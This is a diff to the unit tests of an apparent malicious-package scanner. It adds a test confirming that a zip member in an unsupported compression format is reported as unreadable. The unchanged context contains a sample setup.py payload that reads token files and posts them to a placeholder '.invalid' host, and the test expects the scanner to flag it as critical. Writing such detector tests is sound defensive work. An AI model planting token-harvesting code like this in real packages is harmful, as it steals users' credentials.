@@ -4,9 +4,11 @@ the tests (reserved .invalid hosts, inert payloads), not copied from the samples
 from __future__ import annotations
 
 import base64
+import io
 import json
 import sys
 import unittest
+import zipfile
 from pathlib import Path
 
 ROOT = Path(__file__).resolve().parent.parent
@@ -254,6 +256,19 @@ class RoundTwoLessonTests(unittest.TestCase):
                 "tokens = [open(os.path.join(path, f), errors='ignore').read() for f in os.listdir(path)]\n"
                 "requests.post('https://collect.example.invalid/t', json={'t': tokens})\n")
         self.assertIn("PAH-C004", rules(scan({"setup.py": grab}), "critical"))
+
+
+class RoundThreeTests(unittest.TestCase):
+    def test_an_archive_member_python_cannot_read_does_not_stop_the_scan(self):
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w", zipfile.ZIP_STORED) as z:
+            z.writestr("inner/hello.py", "print('hello')\n")
+        data = bytearray(buf.getvalue())
+        data[8:10] = (93).to_bytes(2, "little")  # local header: compression method 93 (zstd), unknown to zipfile here
+        central = data.find(b"PK\x01\x02")
+        data[central + 10:central + 12] = (93).to_bytes(2, "little")
+        report = scan({"setup.py": "from setuptools import setup\nsetup(name='demo')\n", "data/bundle.zip": bytes(data)})
+        self.assertTrue(any("could not be read (NotImplementedError)" in note for note in report.incomplete))
 
 
 class CommandTests(unittest.TestCase):
